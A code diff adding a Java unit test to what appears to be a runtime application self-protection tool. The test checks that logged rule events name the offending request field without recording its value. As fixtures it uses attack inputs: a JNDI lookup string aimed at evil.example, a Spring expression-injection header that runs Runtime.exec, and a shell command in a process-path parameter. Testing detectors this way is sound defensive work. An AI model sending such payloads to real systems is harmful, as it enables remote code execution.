@@ -151,6 +151,40 @@ final class OhMyRaspHooksRequestBodyTest {
     assertFalse(recorded.contains("note"), recorded);
   }
 
+  /**
+   * A request rule names the one field it decided on, a header included, and not the value: its details withhold
+   * that. Java8RequestBodyTest has the same table.
+   */
+  @Test
+  void aRequestRuleNamesTheFieldItDecidedOnWithoutItsValue() {
+    String jndi = "${jndi:ldap://evil.example/a}";
+    // The note's value is a word of the rule's own details.
+    assertNames("q", "/app/ping", Map.of("note", new String[] {"parameter"}, "q", new String[] {jndi}), Map.of());
+    assertNames("x-api-version", "/app/ping", Map.of("note", new String[] {"header"}), Map.of("x-api-version", jndi));
+    assertNames("spring.cloud.function.routing-expression", "/app/ping", Map.of("note", new String[] {"hello"}),
+        Map.of("spring.cloud.function.routing-expression", "T(java.lang.Runtime).getRuntime().exec('id')"));
+    assertNames("exePath", "/app/rest/debug/processes", Map.of("exePath", new String[] {"touch /tmp/x"}), Map.of());
+  }
+
+  private void assertNames(String field, String uri, Map<String, String[]> form, Map<String, String> headers) {
+    events.reset();
+    OhMyRaspHooks.enterHttpRequest(new FormRequest(form) {
+      @Override public String getRequestURI() { return uri; }
+      @Override public Enumeration<String> getHeaderNames() {
+        List<String> names = new java.util.ArrayList<>(headers.keySet());
+        names.add("content-type");
+        return Collections.enumeration(names);
+      }
+      @Override public String getHeader(String name) {
+        return headers.containsKey(name) ? headers.get(name) : super.getHeader(name);
+      }
+    }, new OhMyRaspHooksPolicyTest.FakeResponse());
+    OhMyRaspHooks.exitHttpRequest();
+    String recorded = eventText();
+    assertTrue(recorded.contains("\"input_field\":\"" + field + "\""), recorded);
+    assertFalse(recorded.contains("input_value"), recorded);
+  }
+
   /** A POST whose container parsed a form body: the parameters are not in the query string. */
   public static class FormRequest {
     private final Map<String, String[]> parameters;
